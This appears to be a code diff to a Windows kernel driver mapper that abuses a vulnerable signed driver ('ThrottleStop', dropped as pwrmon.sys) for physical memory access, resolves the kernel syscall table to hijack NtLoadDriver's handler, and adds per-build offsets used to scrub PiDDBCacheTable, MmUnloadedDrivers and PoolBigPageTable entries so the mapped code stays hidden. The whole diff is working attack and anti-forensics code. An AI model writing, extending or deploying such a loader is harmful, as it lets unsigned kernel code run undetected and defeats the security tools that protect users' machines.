@@ -994,18 +994,30 @@ static bool build_image(const std::wstring& path, std::vector<uint8_t>& raw,
 static const wchar_t* VULN_NAME = L"ThrottleStop";
 static const wchar_t* DROP_FILE = L"C:\\Windows\\Temp\\pwrmon.sys";
 
-// offsets for nt 10.0.19041.6456, the kernel blob checks them before it touches
-// anything. if windows updates and moves them the scrub just gets skipped.
-static const uint64_t RVA_PIDDB_LOCK   = 0xC44B40ULL;
-static const uint64_t RVA_PIDDB_TABLE  = 0xD2F000ULL;
-static const uint64_t RVA_UNLOADED_PTR = 0xC2A440ULL;
-static const uint64_t RVA_KSDT         = 0xE018C0ULL;
-static const uint64_t RVA_POOLBIG_TABLE = 0xC16B70ULL;
-static const uint64_t RVA_POOLBIG_SIZE  = 0xC16B88ULL;
-// only touch the pi/ddb + unloaded + poolbig globals on the exact nt build they
-// came from. on any other nt version those RVAs point at different globals and
-// calling ExAcquireResourceExclusiveLite on the wrong one bugchecks (0x18).
-static const uint32_t TESTED_NT_TS = 0x1C62BEE3u;
+// per-nt-build globals. all are checked by timestamp before any of them get
+// touched - wrong piddb lock RVA = ExAcquireResourceExclusiveLite on random data
+// = bugcheck 0x18. add new builds here, everything else maps without scrubbing.
+struct nt_build {
+    uint32_t ts;
+    const char* ver;
+    uint64_t piddb_lock;
+    uint64_t piddb_table;
+    uint64_t unloaded;
+    uint64_t poolbig_table;
+    uint64_t poolbig_size;
+};
+
+static const nt_build kBuilds[] = {
+    { 0x1C62BEE3u, "19041.6456", 0xC44B40, 0xD2F000, 0xC2A440, 0xC16B70, 0xC16B88 },
+    { 0xEAEB45C9u, "19041.3324", 0xC44A80, 0xD2F000, 0xC2A7F8, 0xC169E8, 0xC169E0 },
+};
+static const uint64_t RVA_KSDT = 0xE018C0ULL;
+
+static const nt_build* find_build(uint32_t ts) {
+    for (const auto& b : kBuilds)
+        if (b.ts == ts) return &b;
+    return nullptr;
+}
 
 static bool start_byovd(pm::physmem& pm) {
     if (pm.open()) {
@@ -1107,55 +1119,102 @@ static void stop_byovd()
 
 // nt base / ssdt / cave
 
+// SystemModuleInformation works on 24H2 where EnumDeviceDrivers sometimes
+// returns a bogus nt base. structs are stable x64 layouts.
+struct rtl_mod_info {
+    uint64_t section, mapped_base, image_base;
+    uint32_t image_size, flags;
+    uint16_t load_order, init_order, load_count, offset_to_name;
+    uint8_t full_path[256];
+};
+struct rtl_mod_list { uint32_t count; rtl_mod_info mods[1]; };
+
 static uint64_t get_nt_base() {
+    HMODULE nt = GetModuleHandleW(L"ntdll.dll");
+    auto qsi = (NTSTATUS (NTAPI*)(ULONG, PVOID, ULONG, PULONG))GetProcAddress(nt, "NtQuerySystemInformation");
+    if (qsi) {
+        ULONG need = 0;
+        std::vector<uint8_t> buf(2 * 1024 * 1024);
+        NTSTATUS st = qsi(11, buf.data(), (ULONG)buf.size(), &need);
+        if (st == 0xC0000004 && need > buf.size()) {
+            buf.resize(need + 0x1000);
+            st = qsi(11, buf.data(), (ULONG)buf.size(), &need);
+        }
+        if (st >= 0) {
+            auto* ml = (rtl_mod_list*)buf.data();
+            for (uint32_t i = 0; i < ml->count && i < 4096; i++) {
+                const char* p = (const char*)ml->mods[i].full_path;
+                const char* base = strrchr(p, '\\');
+                base = base ? base + 1 : p;
+                if (strstr(base, "ntoskrnl") || strstr(base, "ntkrnlmp")) {
+                    if (ml->mods[i].image_base) return (uint64_t)ml->mods[i].image_base;
+                }
+            }
+        }
+    }
     std::vector<uint64_t> bases; std::vector<std::wstring> names;
     if (!driver_list(bases, names)) return 0;
     for (size_t i = 0; i < names.size(); i++) {
         if (arg_is(names[i], L"ntoskrnl.exe")) return bases[i];
     }
-    WARN("ntoskrnl.exe not found in device list; falling back to first entry");
+    WARN("ntoskrnl.exe not in module list, using first driver base");
     return bases.empty() ? 0 : bases[0];
 }
 
 static bool get_handler(pm::physmem& pm, pefile& ntpe, uint64_t ntb, uint64_t ntphys,
-                                 uint32_t scno, uint32_t* out_rva, uint64_t* out_pa) {
-    auto section_exec_containing = [&](uint32_t rva) -> bool {
+                        uint32_t scno, uint32_t* out_rva, uint64_t* out_pa) {
+    const uint32_t img_sz = ntpe.size_of_image();
+    auto exec_rva = [&](uint32_t rva, uint32_t* va_out, uint32_t* span_out) -> bool {
         for (int i = 0; i < ntpe.num_sections(); i++) {
             uint8_t* s = ntpe.sections() + i * 40;
-            uint32_t chars = *(uint32_t*)(s + 36);
-            if (!(chars & 0x20000000)) continue; // IMAGE_SCN_MEM_EXECUTE
-            uint32_t vsz = *(uint32_t*)(s + 8);
-            uint32_t va = *(uint32_t*)(s + 12);
-            uint32_t rsz = *(uint32_t*)(s + 16);
+            if (!(*(uint32_t*)(s + 36) & 0x20000000)) continue;
+            uint32_t vsz = *(uint32_t*)(s + 8), va = *(uint32_t*)(s + 12), rsz = *(uint32_t*)(s + 16);
             uint32_t span = std::max(vsz, rsz);
-            if (rva >= va && rva < va + span) return true;
+            if (rva >= va && rva < va + span) {
+                if (va_out) *va_out = va;
+                if (span_out) *span_out = span;
+                return true;
+            }
         }
         return false;
     };
+    // mode 0: direct nt rva (19041+). mode 1: table_va + (ent>>4), mode 2: ntbase + (ent>>4)
+    auto decode = [&](uint64_t table_va, uint32_t table_rva, uint32_t idx, int mode,
+                      uint32_t* hrva_out, uint64_t* hpa_out) -> bool {
+        int32_t ent = pm.read<int32_t>(ntphys + table_rva + (uint64_t)idx * 4);
+        if (!ent) return false;
+        uint64_t hva = 0;
+        if (mode == 0) hva = ntb + (uint64_t)(uint32_t)ent;
+        else if (mode == 1) { if (ent <= 0) return false; hva = table_va + (uint64_t)(ent >> 4); }
+        else hva = ntb + ((uint64_t)(uint32_t)ent >> 4);
+        if (hva < ntb || hva >= ntb + img_sz) return false;
+        uint32_t hrva = (uint32_t)(hva - ntb);
+        if (!exec_rva(hrva, nullptr, nullptr)) return false;
+        uint64_t hpa = ntphys + hrva;
+        uint8_t code[4] = {};
+        if (!pm.read(hpa, code, sizeof(code))) return false;
+        if (code[0] == 0xCC || code[0] == 0x00) return false;
+        if (hrva_out) *hrva_out = hrva;
+        if (hpa_out) *hpa_out = hpa;
+        return true;
+    };
     auto try_table = [&](uint64_t table_va, uint32_t* hrva_out, uint64_t* hpa_out) -> bool {
-        if (table_va < ntb || table_va >= ntb + ntpe.size_of_image()) return false;
+        if (table_va < ntb || table_va >= ntb + img_sz) return false;
         uint64_t table_rva = table_va - ntb;
-        if (table_rva + (uint64_t)scno * 4 + 4 > ntpe.size_of_image()) return false;
-        int32_t ent = pm.read<int32_t>(ntphys + table_rva + (uint64_t)scno * 4);
-        if (ent == 0) return false;
-        // on 19041+ this table holds direct nt rvas. old builds used (entry>>4)
-        // relative to the table, try both
-        uint64_t cand[3];
-        int nc = 0;
-        cand[nc++] = ntb + (uint64_t)(uint32_t)ent;
-        if (ent > 0) cand[nc++] = table_va + (uint64_t)(ent >> 4);
-        cand[nc++] = ntb + ((uint64_t)(uint32_t)ent >> 4);
-        for (int ci = 0; ci < nc; ci++) {
-            uint64_t hva = cand[ci];
-            if (hva < ntb || hva >= ntb + ntpe.size_of_image()) continue;
-            uint32_t hrva = (uint32_t)(hva - ntb);
-            if (!section_exec_containing(hrva)) continue;
-            uint64_t hpa = ntphys + hrva;
-            uint8_t code[8] = {};
-            if (!pm.read(hpa, code, sizeof(code))) continue;
-            if (code[0] == 0xCC || code[0] == 0x00) continue;
-            *hrva_out = hrva; *hpa_out = hpa;
-            return true;
+        if (table_va < ntb + 0x1000 && table_rva < 0x1000) return false;
+        if (table_rva + (uint64_t)scno * 4 + 4 > img_sz) return false;
+        // validate against the whole syscall range, not just one entry. a random
+        // qword table cant make 200+ entries all land in executable sections.
+        for (int mode = 0; mode < 3; mode++) {
+            int bad = 0;
+            for (uint32_t i = 0; i <= scno; i++) {
+                if (!decode(table_va, (uint32_t)table_rva, i, mode, nullptr, nullptr)) {
+                    bad++;
+                    if (bad > 1) break;
+                }
+            }
+            if (bad <= 1 && decode(table_va, (uint32_t)table_rva, scno, mode, hrva_out, hpa_out))
+                return true;
         }
         return false;
     };
@@ -1165,24 +1224,24 @@ static bool get_handler(pm::physmem& pm, pefile& ntpe, uint64_t ntb, uint64_t nt
         DBG("KSDT[0] (from rva 0x%llx) = 0x%llx", (unsigned long long)RVA_KSDT, (unsigned long long)table_va);
         if (try_table(table_va, out_rva, out_pa)) return true;
     }
-    // constant didnt validate, scan for `lea r10, [ksdt]` and read the adress
-    WARN("KSDT constant did not validate; scanning for lea r10 candidates...");
+    // constant stale or different section layout, find a lea r10,[KSDT] site
+    WARN("KSDT constant did not validate, scanning lea r10 candidates...");
     const uint8_t* d = ntpe.data;
     for (uint32_t i = 0; i + 7 < ntpe.size; i++) {
-        if (d[i] == 0x4C && d[i + 1] == 0x8D && d[i + 2] == 0x15) {
-            int32_t rel = *(const int32_t*)(d + i + 3);
-            uint32_t cand_rva = ntpe.off_to_rva(i) + 7 + (uint32_t)rel;
-            uint64_t cand_table = 0;
-            if (!pm.read(ntphys + cand_rva, &cand_table, 8)) continue;
-            if (try_table(cand_table, out_rva, out_pa)) {
-                LOG("resolved KSDT via pattern scan at rva 0x%x (service table 0x%llx)",
-                    cand_rva, (unsigned long long)cand_table);
-                return true;
-            }
-            if (try_table(ntb + cand_rva, out_rva, out_pa)) {
-                LOG("resolved service table directly at rva 0x%x", cand_rva);
-                return true;
-            }
+        if (d[i] != 0x4C || d[i + 1] != 0x8D || d[i + 2] != 0x15) continue;
+        int32_t rel = *(const int32_t*)(d + i + 3);
+        uint32_t cand_rva = ntpe.off_to_rva(i) + 7 + (uint32_t)rel;
+        if (cand_rva + 8 > img_sz) continue;
+        uint64_t cand_table = 0;
+        if (!pm.read(ntphys + cand_rva, &cand_table, 8)) continue;
+        if (try_table(cand_table, out_rva, out_pa)) {
+            LOG("resolved KSDT via pattern scan at rva 0x%x (service table 0x%llx)",
+                cand_rva, (unsigned long long)cand_table);
+            return true;
+        }
+        if (try_table(ntb + cand_rva, out_rva, out_pa)) {
+            LOG("resolved service table directly at rva 0x%x", cand_rva);
+            return true;
         }
     }
     return false;
@@ -1367,10 +1426,11 @@ int wmain(int argc, wchar_t** argv) {
         GetSystemDirectoryW(sysdir, MAX_PATH);
         std::wstring ntpath = std::wstring(sysdir) + L"\\ntoskrnl.exe";
         if (!ntpe.load(to_str(ntpath).c_str())) { ERR("cannot load disk ntoskrnl.exe"); break; }
-        const bool tested_nt = ntpe.timestamp() == TESTED_NT_TS;
-        LOG("nt disk image: SizeOfImage=0x%x, %u sections, TimeDateStamp=0x%08X", ntpe.size_of_image(), ntpe.num_sections(), ntpe.timestamp());
-        if (!tested_nt)
-            WARN("this nt build is not the 19041.6456 one the trace RVAs were taken from - piddbcache/unloaded/poolbig scrub will be skipped");
+        const nt_build* nb = find_build(ntpe.timestamp());
+        LOG("nt disk image: SizeOfImage=0x%x, %u sections, TimeDateStamp=0x%08X (%s)",
+            ntpe.size_of_image(), ntpe.num_sections(), ntpe.timestamp(), nb ? nb->ver : "unknown build");
+        if (!nb)
+            WARN("no scrub offsets for this nt build - mapping will work but piddb/unloaded/poolbig scrub is skipped");
 
         uint32_t scno = sysno("NtLoadDriver");
         if (!scno) { ERR("cannot read NtLoadDriver syscall number from ntdll"); break; }
@@ -1438,15 +1498,15 @@ int wmain(int argc, wchar_t** argv) {
         lp.nt_base = ntb;
         lp.hal_base = 0;
         lp.entry_rva = pd.entry_rva;
-        lp.piddb_lock_va = tested_nt ? ntb + RVA_PIDDB_LOCK : 0;
-        lp.piddb_table_va = tested_nt ? ntb + RVA_PIDDB_TABLE : 0;
-        lp.unloaded_va = tested_nt ? ntb + RVA_UNLOADED_PTR : 0;
+        lp.piddb_lock_va = nb ? ntb + nb->piddb_lock : 0;
+        lp.piddb_table_va = nb ? ntb + nb->piddb_table : 0;
+        lp.unloaded_va = nb ? ntb + nb->unloaded : 0;
         lp.nt_image_size = ntpe.size_of_image();
         lp.dpc_blob_va = (uint64_t)kDpcBlob;
         lp.dpc_blob_size = kDpcBlob_size;
         lp.dpc_entry_off = kDpcEntryOff;
-        lp.poolbig_table_va = tested_nt ? ntb + RVA_POOLBIG_TABLE : 0;
-        lp.poolbig_size_va = tested_nt ? ntb + RVA_POOLBIG_SIZE : 0;
+        lp.poolbig_table_va = nb ? ntb + nb->poolbig_table : 0;
+        lp.poolbig_size_va = nb ? ntb + nb->poolbig_size : 0;
         LOG("params: image=0x%llx size=0x%x entry=0x%x dpc_blob=0x%x(+0x%x) poolbig_table=0x%llx",
             (unsigned long long)lp.user_image, lp.image_size, pd.entry_rva,
             kDpcBlob_size, kDpcEntryOff, (unsigned long long)lp.poolbig_table_va);
@@ -1537,7 +1597,7 @@ int wmain(int argc, wchar_t** argv) {
             else WARN("mapped image header NOT verified zero (marker=0x%llx)", (unsigned long long)lp.verify_marker);
             if (lp.bigpool_status == 1) OK("PoolBigPageTable entry cleared (executable pool allocation hidden)");
             else if (lp.bigpool_status == 2) WARN("PoolBigPageTable entry found but size/tag validation failed - not cleared");
-            else if (lp.bigpool_status == 0x10 && !tested_nt) LOG("PoolBigPageTable cleanup skipped (unknown nt build)");
+            else if (lp.bigpool_status == 0x10 && !nb) LOG("PoolBigPageTable cleanup skipped (unknown nt build)");
             else WARN("PoolBigPageTable entry not found/not cleared (status=%llu)", (unsigned long long)lp.bigpool_status);
         }
         success = mapped;
